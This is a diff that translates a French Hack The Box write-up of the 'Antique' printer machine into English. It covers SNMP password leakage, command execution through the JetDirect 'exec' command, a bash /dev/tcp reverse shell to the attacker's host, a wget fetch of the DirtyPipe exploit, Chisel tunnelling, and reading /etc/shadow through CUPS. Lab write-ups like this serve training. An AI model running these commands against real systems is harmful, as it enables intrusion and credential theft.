@@ -35,21 +35,21 @@ Skills:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap
 
 <figure><img src="../../../.gitbook/assets/image (2497).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2498).png" alt="" width="563"><figcaption></figcaption></figure>
 
 ### Scan TCP:
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv -min-rate 5000 10.10.11.107 -oG allPorts
@@ -57,15 +57,15 @@ nmap -p- --open -sS -n -Pn -vvv -min-rate 5000 10.10.11.107 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{DEF431B0-F0DE-4462-AC3C-38F8E3C217B6}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (23,7777)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (23.7777)
 
 <figure><img src="../../../.gitbook/assets/image (2499).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port version scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p23,7777 10.10.11.107 -oN targeted
@@ -75,23 +75,23 @@ nmap -sCV -p23,7777 10.10.11.107 -oN targeted
 
 ### Scan UDP:
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Nous effectuons également un scan sur les ports UDP avec **Nmap** :
+We also perform a scan on UDP ports with **Nmap**:
 
 ```bash
 nmap -sU --open -vvv -n 10.10.11.107 -oG allPortsUDP
 ```
 
-Nous extrayons à nouveau les résultats avec `extractPorts`, et nous observons l'ouverture du port **161**, utilisé par SNMP.:
+We extract the results again with `extractPorts`, and we observe the opening of port **161**, used by SNMP.:
 
 <figure><img src="../../../.gitbook/assets/image (2500).png" alt=""><figcaption></figcaption></figure>
 
-## Exploration des Services
+## Exploring Services
 
 ### Port 23 (Telnet) – HP JetDirect
 
-Lors de la tentative de connexion sur le port **23** via **Telnet**, nous rencontrons un service HP JetDirect qui nous demande un mot de passe. Nous pouvons tenter de nous connecter avec :
+When trying to connect on port **23** via **Telnet**, we encounter an HP JetDirect service that asks us for a password. We can try to connect with:
 
 ```bash
 nc -vn 10.10.11.107 23
@@ -103,7 +103,7 @@ nc -vn 10.10.11.107 23
 
 {% embed url="https://book.hacktricks.xyz/network-services-pentesting/pentesting-snmp" %}
 
-Nous utilisons **snmpbulkwalk** pour énumérer les services SNMP exposés sur le port **161** :
+We use **snmpbulkwalk** to enumerate the SNMP services exposed on port **161**:
 
 ```bash
 snmpbulkwalk -c public -v2c 10.10.11.107 .
@@ -115,7 +115,7 @@ snmpbulkwalk -c public -v2c 10.10.11.107 .
 50 40 73 73 77 30 72 64 40 31 32 33 21 21 31 32 33 1 3 9 17 18 19 22 23 25 26 27 30 31 33 34 35 37 38 39 42 43 49 50 51 54 57 58 61 65 74 75 79 82 83 86 90 91 94 95 98 103 106 111 114 115 119 122 123 126 130 131 134 135
 ```
 
-Cela nous donne une chaîne de caractères hexadécimale que nous convertissons en ASCII pour en obtenir le contenu lisible :
+This gives us a hexadecimal character string which we convert to ASCII to obtain the readable content:
 
 {% code overflow="wrap" %}
 ```bash
@@ -125,7 +125,7 @@ echo "50 40 73 73 77 30 72 64 40 31 32 33 21 21 31 32 33 1 3 9 17 18 19 22 23 25
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/{3C9FCEF8-EF3C-44F5-A74E-144C7CB7B5DB}.png" alt=""><figcaption></figcaption></figure></div>
 
-Cette chaîne contient des informations intéressantes, mais rien d'immédiatement utile pour l'exploitation.
+This channel contains some interesting information, but nothing immediately useful for exploitation.
 
 ```bash
 nc -vn 10.10.11.107 23
@@ -134,7 +134,7 @@ P@ssw0rd@123!!123
 
 <figure><img src="../../../.gitbook/assets/{6F1E205F-49A7-4CA9-A25C-5F8CE6E9A5C5}.png" alt=""><figcaption></figcaption></figure>
 
-En tentant d'injecter une chaîne comme mot de passe sur le port 23 (JetDirect), nous utilisons des tentatives telles que :
+When attempting to inject a string as a password on port 23 (JetDirect), we use attempts such as:
 
 ```bash
 P@ssw0rd@123!!123
@@ -144,7 +144,7 @@ P@ssw0rd@123!!123
 
 ## Network Printer Abuse
 
-Nous avons détecté qu'il est possible d'exécuter des commandes à travers l'imprimante réseau. L'exploitation de cette vulnérabilité repose sur la commande `exec` qui permet d'injecter des commandes à distance. Par exemple :
+We have detected that it is possible to execute commands through the network printer. Exploitation of this vulnerability relies on the `exec` command which allows remote commands to be injected. For example:
 
 ```bash
 exec id
@@ -152,11 +152,11 @@ exec id
 
 <figure><img src="../../../.gitbook/assets/image (2501).png" alt=""><figcaption></figcaption></figure>
 
-Cela renvoie les informations d'identification système et permet l'exécution d'autres commandes.
+This returns system credentials and allows other commands to be executed.
 
 **Reverse Shell**
 
-Nous établissons une reverse shell en utilisant **nc** sur le port **443** de la machine attaquante :
+We establish a reverse shell using **nc** on port **443** of the attacking machine:
 
 ```bash
 nc -nvlp 443
@@ -168,7 +168,7 @@ exec bash -c "bash -i >& /dev/tcp/10.10.14.4/443 0>&1"
 
 <figure><img src="../../../.gitbook/assets/image (2502).png" alt=""><figcaption></figcaption></figure>
 
-Ensuite, nous manipulons la session shell pour obtenir un meilleur contrôle :
+Next, we manipulate the shell session to gain better control:
 
 ```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
@@ -191,20 +191,20 @@ stty rows 44 columns 184
 
 {% embed url="https://github.com/Arinerron/CVE-2022-0847-DirtyPipe-Exploit" %}
 
-Nous avons vérifié si la machine était vulnérable à l'exploitation DirtyPipe, un bug qui permet de modifier les fichiers système en cours d'exécution. Nous avons trouvé que la machine disposait de **gcc**, un compilateur C, disponible à l'emplacement `/usr/bin/gcc`.
+We checked to see if the machine was vulnerable to the DirtyPipe exploit, a bug that allows modification of running system files. We found that the machine had **gcc**, a C compiler, available at location `/usr/bin/gcc`.
 
 ```bash
 lp@antique:/home/lp$ which gcc
 /usr/bin/gcc
 ```
 
-Ensuite, nous avons utilisé **Python3** pour transférer l'exploit depuis notre machine locale vers la machine cible. Sur notre machine locale, nous avons lancé un serveur HTTP pour héberger l'exploit :
+Next, we used **Python3** to transfer the exploit from our local machine to the target machine. On our local machine, we launched an HTTP server to host the exploit:
 
 ```bash
 python3 -m http.server
 ```
 
-Sur la machine victime, nous avons téléchargé l'exploit :
+On the victim machine, we downloaded the exploit:
 
 ```bash
 wget http://10.10.14.4/exploit.c
@@ -212,41 +212,41 @@ wget http://10.10.14.4/exploit.c
 
 <figure><img src="../../../.gitbook/assets/image (1027).png" alt=""><figcaption></figcaption></figure>
 
-Une fois l'exploit récupéré, nous avons compilé le fichier C avec **gcc** :
+Once the exploit was recovered, we compiled the C file with **gcc**:
 
 ```bash
 gcc exploit.c -o exploit
 ```
 
 {% hint style="info" %}
-L'exploit modifie le fichier `/etc/passwd` en injectant un hash de mot de passe, et ajoute un utilisateur `aaron` avec un mot de passe spécifique, le tout pour permettre une élévation de privilèges.
+The exploit modifies the `/etc/passwd` file by injecting a password hash, and adds a user `aaron` with a specific password, all to enable privilege escalation.
 {% endhint %}
 
 <figure><img src="../../../.gitbook/assets/{05D94990-84EC-461B-BE38-3349B04D7B5F}.png" alt=""><figcaption></figcaption></figure>
 
-Finalement, il suffit d'exécuter le script :
+Finally, just run the script:
 
 ```bash
 ./exploit
 ```
 
-Cela nous permet d'obtenir un accès **`root`** à la machine
+This allows us to gain `root`** access to the machine
 
 <figure><img src="../../../.gitbook/assets/image (1028).png" alt=""><figcaption></figcaption></figure>
 
-## 2. Redirection de Port avec Chisel
+## 2. Port Forwarding with Chisel
 
-En inspectant les ports ouverts sur la machine cible, nous avons trouvé le port **631** (utilisé par CUPS). En utilisant la commande suivante, nous avons confirmé la présence d'un service CUPS :
+By inspecting the open ports on the target machine, we found port **631** (used by CUPS). Using the following command, we confirmed the presence of a CUPS service:
 
 ```bash
 netstat -nat
 ```
 
-Le service CUPS est en version **1.6.1** et nous avons identifié qu'il pourrait être vulnérable. Pour rediriger ce port, nous avons utilisé **Chisel**, un outil de tunneling.
+The CUPS service is in version **1.6.1** and we have identified that it may be vulnerable. To redirect this port, we used **Chisel**, a tunneling tool.
 
 <figure><img src="../../../.gitbook/assets/image (1030).png" alt=""><figcaption></figcaption></figure>
 
-Nous avons d'abord compilé Chisel sur notre machine locale :
+We first compiled Chisel on our local machine:
 
 {% embed url="https://github.com/jpillora/chisel" %}
 
@@ -255,7 +255,7 @@ go build -ldflags "-s -w" .
 upx chisel
 ```
 
-Ensuite, nous avons transféré l'exécutable Chisel vers la machine victime via un serveur HTTP Python3 :
+Next, we transferred the Chisel executable to the victim machine via a Python3 HTTP server:
 
 ```bash
 python3 -m http.server 8080
@@ -264,13 +264,13 @@ wget http://10.10.14.4:8080/chisel
 
 <figure><img src="../../../.gitbook/assets/image (1031).png" alt=""><figcaption></figcaption></figure>
 
-Sur notre machine, nous avons démarré le serveur Chisel :
+On our machine, we started the Chisel server:
 
 ```bash
 chisel server -p 8888 -reverse
 ```
 
-Puis, sur la machine victime, nous avons configuré le client Chisel pour rediriger le port 631 vers notre machine locale :
+Then, on the victim machine, we configured the Chisel client to redirect port 631 to our local machine:
 
 ```bash
 ./chisel client 10.10.14.4:8888 R:631:127.0.0.1:631
@@ -278,23 +278,23 @@ Puis, sur la machine victime, nous avons configuré le client Chisel pour rediri
 
 <figure><img src="../../../.gitbook/assets/{78AE4EC8-73DD-4E47-A1AE-8ED8C621C126}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Cela nous permet d'accéder à l'interface web CUPS de la machine cible via un tunnel sécurisé.
+This allows us to access the CUPS web interface of the target machine via a secure tunnel.
 
 ### Exploitation Vulnerability CUPS 1.6.1
 
 {% embed url="https://github.com/rapid7/metasploit-framework/blob/master/modules/post/multi/escalate/cups_root_file_read.rb" %}
 
-En utilisant **cupsctl**, nous avons modifié la configuration du service **CUPS** pour rediriger le fichier **ErrorLog** vers un fichier sensible, comme **/etc/shadow**. Cela permet de lire ce fichier en tant que root via l'interface web de CUPS.
+Using **cupsctl**, we modified the **CUPS** service configuration to redirect the **ErrorLog** file to a sensitive file, like **/etc/shadow**. This allows this file to be read as root via the CUPS web interface.
 
-Commande pour modifier la configuration :
+Command to modify the configuration:
 
 ```bash
 cupsctl ErrorLog=/etc/shadow
 ```
 
-Nous avons ensuite accédé à l'interface web de CUPS en visitant l'URL suivante sur le serveur CUPS via notre tunnel:
+We then accessed the CUPS web interface by visiting the following URL on the CUPS server through our tunnel:
 
-Cela a permis de visualiser le contenu du fichier **/etc/shadow** et d'obtenir le flag `root.txt`.
+This made it possible to view the contents of the **/etc/shadow** file and obtain the `root.txt` flag.
 
 <figure><img src="../../../.gitbook/assets/image (1032).png" alt=""><figcaption></figcaption></figure>
 
